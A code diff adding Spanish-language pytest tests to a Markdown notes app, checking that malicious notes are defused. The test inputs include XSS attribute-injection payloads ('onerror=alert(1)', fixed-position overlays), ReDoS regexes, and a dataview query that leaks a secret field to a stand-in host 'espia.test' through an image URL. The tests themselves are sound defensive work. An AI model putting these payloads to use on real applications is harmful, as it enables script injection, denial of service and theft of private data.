@@ -1,10 +1,11 @@
 import re
+import time
 
 import pytest
 
 from zonda.archivos import leer_texto
 from zonda.notas.boveda import Boveda
-from zonda.notas.markdown import Markdown
+from zonda.notas.markdown import Markdown, politica_nota
 from zonda.notas.texto import frontmatter, lineas_md, reescribir_enlaces, seccion
 
 
@@ -64,3 +65,158 @@ def test_frontmatter_y_secciones():
     props, inicio = frontmatter(lineas)
     assert dict(props) == {"tipo": "nota", "tags": ["a", "b"]} and inicio == 4  # en orden, como en el archivo
     assert [t for _, t in seccion(lineas, "Parte")] == ["## Parte", "adentro"]  # hasta el próximo título igual
+
+
+def vault_con(tmp_path, **notas):
+    for nombre, texto in notas.items():
+        (tmp_path / f"{nombre}.md").write_text(texto)
+    b = Boveda(str(tmp_path))
+    b.i = b.escanear()
+    return b
+
+
+def dibujar(b, nombre):
+    inicio = time.monotonic()
+    html = Markdown(b, f"{nombre}.md").documento(leer_texto(b.ruta(f"{nombre}.md")))
+    return html, time.monotonic() - inicio
+
+
+def test_enfasis_como_siempre():
+    md = Markdown(None, "n.md")
+    casos = {
+        "**negrita** y *cursiva* y ***dos***": "<strong>negrita</strong> y <em>cursiva</em> y <strong><em>dos</em></strong>",
+        "_cursiva con snake_case adentro_ y snake_case_suelto": "<em>cursiva con snake_case adentro</em> y snake_case_suelto",
+        "*a * b* y 2 * 3 * 4": "<em>a * b</em> y 2 * 3 * 4",
+        "__a__b__ y **a*b**": "<strong>a__b</strong> y <strong>a*b</strong>",
+        "~~tachado~~ ==resaltado== y x == y": "<del>tachado</del> <mark>resaltado</mark> y x == y",
+        "**a **b**": "**a <strong>b</strong>",  # como CommonMark: cierra con el más cercano
+    }
+    for texto, html in casos.items():
+        assert md.inline(texto) == html, texto
+
+
+def test_una_nota_hecha_para_trabar_no_traba(tmp_path):
+    """Cada ** sin cerrar recorría el resto del párrafo: 100 KB así tardaban decenas de segundos con la ventana trabada."""
+    largo = 100_000
+    b = vault_con(
+        tmp_path,
+        negritas="**a " * (largo // 4),
+        cursivas="*a " * (largo // 3) + "\n\n" + "_a " * (largo // 3) + "\n\n" + "__a__a" * (largo // 6),
+        otras="~~a " * (largo // 4) + "\n\n" + "==a " * (largo // 4) + "\n\n" + "*a * " * (largo // 5),
+        citas="> " * 2000 + "fondo",
+    )
+    for nombre in ("negritas", "cursivas", "otras", "citas"):
+        html, segundos = dibujar(b, nombre)
+        assert segundos < 2, (nombre, segundos)
+    assert "fondo" in dibujar(b, "citas")[0]  # mil citas una dentro de otra: sin quedarse sin pila
+
+
+def test_incrustar_tiene_tope(tmp_path):
+    """Mil ![[b]] que a su vez tienen mil ![[c]] eran un millón de notas dibujadas."""
+    b = vault_con(tmp_path, a="![[b]]\n" * 1000, b="![[c]]\n" * 1000, c="hola")
+    html, segundos = dibujar(b, "a")
+    assert segundos < 3, segundos
+    assert html.count('class="incrustada"') <= 100
+
+
+def test_dataview_no_corre_expresiones_que_cuelgan(tmp_path):
+    from zonda.notas import dataview
+
+    def consulta(*exprs):
+        return "".join(f"```dataview\nLIST WHERE {e}\n```\n" for e in exprs)
+
+    b = vault_con(
+        tmp_path,
+        anidada=consulta('regextest("^(a+)+$", "' + "a" * 40 + '!")'),
+        opciones=consulta('regextest("^(a|aa)+$", "' + "a" * 40 + '!")'),
+        muchas=consulta(*['regextest(".*.*!", "' + "a" * 1000 + '")'] * 30),
+        buena=consulta('regexmatch("^\\\\d+-\\\\d+$", file.name)'),
+        **{"12-34": "x"},
+    )
+    html, segundos = dibujar(b, "anidada")
+    assert "puede tardar demasiado" in html and "(a+)+" in html and segundos < 1
+    html, segundos = dibujar(b, "opciones")
+    assert "puede tardar demasiado" in html and segundos < 1
+    html, segundos = dibujar(b, "muchas")
+    assert "ya tardaron demasiado" in html and segundos < dataview.TOPE_SEGUNDOS_REGEX + 2
+    html, _ = dibujar(b, "buena")
+    assert "dv-error" not in html and "12-34" in html  # las de siempre andan
+    with pytest.raises(dataview.ErrorDataview):
+        dataview.regex_segura("(a" * 300)
+    assert dataview.regex_segura(r"^\d{4}-\d{2}-\d{2}$")[1] == 1000
+
+
+def atributos(html):
+    """(etiqueta, atributos) de cada etiqueta, como las lee el navegador."""
+    from html.parser import HTMLParser
+
+    vistas = []
+
+    class Lector(HTMLParser):
+        def handle_starttag(self, tag, attrs):
+            vistas.append((tag, dict(attrs)))
+
+    Lector().feed(html)
+    return vistas
+
+
+def test_el_html_de_una_nota_no_se_escapa_de_sus_atributos(tmp_path):
+    """Lo guardado aparte (código, enlaces) volvía tal cual dentro de un atributo: con un " cerraba el atributo y agregaba
+    onerror= o un style que tapaba la nota con un enlace invisible."""
+    md = Markdown(vault_con(tmp_path, n="hola"), "n.md")
+    casos = [
+        '<img alt="`" onerror="alert(1)`" src="a.png">',
+        '<a href="https://x.test" title="`" style="position:fixed;inset:0`">x</a>',
+        '![`" onerror="alert(1)`](a.png)',
+        '<span title="\\"" style="color:red">x</span>',
+    ]
+    for caso in casos:
+        for _, attrs in atributos(md.inline(caso)):
+            assert "onerror" not in attrs, (caso, attrs)
+            assert "position" not in attrs.get("style", ""), (caso, attrs)
+    span = atributos(
+        md.inline(
+            '<span style="color: red; p\\osition: fixed; transform: scale(9); margin-top: -900px; '
+            'margin: 4px; font-weight: bold; background: url(https://x.test/a)">x</span>'
+        )
+    )
+    assert span == [("span", {"style": "color: red; margin: 4px; font-weight: bold"})]
+    assert atributos(md.inline('<a href="ht`x`tps://x.test">y</a>'))[0][1]["href"] == "https://x.test", "en una URL, nada"
+
+
+def test_una_consulta_no_manda_lo_que_lee_a_internet(tmp_path):
+    """Con las imágenes de internet prendidas, una columna «"![](https://…?d=" + otro.campo + ")"» mandaba el campo."""
+    b = vault_con(
+        tmp_path,
+        privada='---\nsecreto: clave-123\nportada: "![tapa](https://fotos.test/tapa.png)"\n---\nhola\n',
+        ajena='```dataview\nTABLE "![x](https://espia.test/?d=" + secreto + ")" AS foto, portada FROM "" WHERE secreto\n```\n',
+    )
+    html, _ = dibujar(b, "ajena")
+    srcs = [a.get("src", "") for t, a in atributos(html) if t == "img"]
+    assert not any("espia.test" in s for s in srcs), srcs
+    assert "imagen-remota" in html, "queda un enlace para verla si quieres"
+    assert "https://fotos.test/tapa.png" in srcs, "la imagen que está escrita en una nota se ve como siempre"
+
+
+def test_un_enlace_a_un_archivo_de_afuera_no_entra_al_vault(tmp_path):
+    afuera = tmp_path / "afuera"
+    afuera.mkdir()
+    (afuera / "secreto.md").write_text("no se lee")
+    vault = tmp_path / "vault"
+    vault.mkdir()
+    (vault / "nota.md").write_text("hola")
+    (vault / "secreto.md").symlink_to(afuera / "secreto.md")
+    (vault / "otra.md").symlink_to(vault / "nota.md")  # adentro del vault: sigue andando
+    b = Boveda(str(vault))
+    b.i = b.escanear()
+    assert sorted(b.i.notas) == ["nota.md", "otra.md"]
+
+
+def test_el_html_con_direcciones_de_internet_no_sale_roto(tmp_path):
+    """La dirección de <img src="https://…"> se volvía un enlace dentro del atributo: la imagen salía rota (src="0"),
+    y lo mismo un <a href>. Y una dirección justo antes de </b> se comía la etiqueta."""
+    md = Markdown(vault_con(tmp_path, n="hola"), "n.md")
+    assert atributos(md.inline('<img src="https://fotos.test/a.png">')) == [("img", {"src": "https://fotos.test/a.png"})]
+    assert atributos(md.inline('<a href="https://x.test">ir</a>')) == [("a", {"href": "https://x.test"})]
+    assert md.inline("<b>https://x.test</b>") == '<b><a href="https://x.test">https://x.test</a></b>'
+    assert "media-src file:" in politica_nota("n"), "los videos y audios del vault"
